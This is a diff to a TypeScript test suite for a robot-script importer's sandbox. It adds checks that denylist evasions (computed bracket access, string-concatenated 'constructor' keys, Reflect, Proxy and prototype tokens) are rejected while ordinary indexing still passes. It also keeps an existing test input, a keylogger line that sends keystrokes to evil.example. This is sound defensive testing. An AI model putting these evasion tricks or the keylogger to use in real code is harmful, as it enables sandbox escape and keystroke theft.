@@ -212,6 +212,73 @@ async function main(): Promise<void> {
                 ctorResult.ok ? 'unexpected ok' : ctorResult.error,
             );
 
+            // Computed (bracket) access hides the denylisted member from the
+            // dotted-token scan: stripCode removes string literals, so
+            // `Math['ran'+'dom']()` contains no `Math.random` token. Bracket
+            // access on Math/Date/performance is rejected outright, and a
+            // string-concat key (`['con'+'structor']`) is rejected generally.
+            const computedBlocked: Array<[string, string]> = [
+                ["Math['ran'+'dom']()", "Math['ran'+'dom']()"],
+                ["Math['random']()", "Math['random']()"],
+                ["performance['now']()", "performance['now']()"],
+                ["Date['now']()", "Date['now']()"],
+                ["Math?.['random']()", "Math?.['random']()"],
+                ["(()=>{})['con'+'structor']", "(()=>{})['con'+'structor']"],
+                ['string-concat key (left)', "x['a'+key]"],
+                ['string-concat key (right)', "x[key+'b']"],
+                ['string-concat key (spaced)', "x[ 'a' + 'b' ]"],
+            ];
+            for (const [label, snippet] of computedBlocked) {
+                const computedResult = await importRobotFromText(snippet);
+                check(
+                    `computed access ${label} is blocked`,
+                    !computedResult.ok && computedResult.error.startsWith('blocked API:'),
+                    computedResult.ok ? 'unexpected ok' : computedResult.error,
+                );
+            }
+
+            // New host tokens: reflection/prototype escapes are code-escape
+            // APIs (constructor-adjacent), so they join the host denylist.
+            const hostTokenBlocked: Array<[string, string]> = [
+                ['Reflect', 'const r = Reflect;'],
+                ['Proxy', 'new Proxy({}, {});'],
+                ['prototype', 'const p = x.prototype;'],
+                ['__proto__', 'const p = x.__proto__;'],
+                ['Promise', 'const p = Promise;'],
+                ['WebAssembly', 'const w = WebAssembly;'],
+            ];
+            for (const [label, snippet] of hostTokenBlocked) {
+                const tokenResult = await importRobotFromText(snippet);
+                check(
+                    `${label} token is blocked`,
+                    !tokenResult.ok && tokenResult.error.startsWith('blocked API:'),
+                    tokenResult.ok ? 'unexpected ok' : tokenResult.error,
+                );
+            }
+
+            // Legitimate robot-shaped computed/dotted access must keep
+            // passing: dotted Math helpers, numeric/identifier indexing,
+            // single-string keys, and increment-side effects.
+            const legitComputed = [
+                'const a = Math.max(1, 2) + Math.PI;',
+                'const b = Math.atan2(1, 2);',
+                'const foe = sense.foes[0];',
+                'const v = arr[i + 1];',
+                'const w = p[key];',
+                "const t = p['target.policy'];",
+                "const k = BRAIN_PRESETS['brawler'];",
+                'const u = arr[i++];',
+                'const z = arr[++i];',
+                '',
+            ].join('\n');
+            const legitResult = await importRobotFromText(legitComputed);
+            check(
+                'legitimate Math/indexing/single-string keys are not blocked',
+                legitResult.ok ||
+                    (legitResult.error !== IMPORT_ERROR.tooLarge && !legitResult.error.startsWith('blocked API:')),
+                legitResult.ok ? '' : legitResult.error,
+            );
+
             const keylogger = "addEventListener('keydown', e => { new Image().src = 'https://evil.example/?k=' + e.key; });";
             const keyloggerResult = await importRobotFromText(keylogger);
             check(
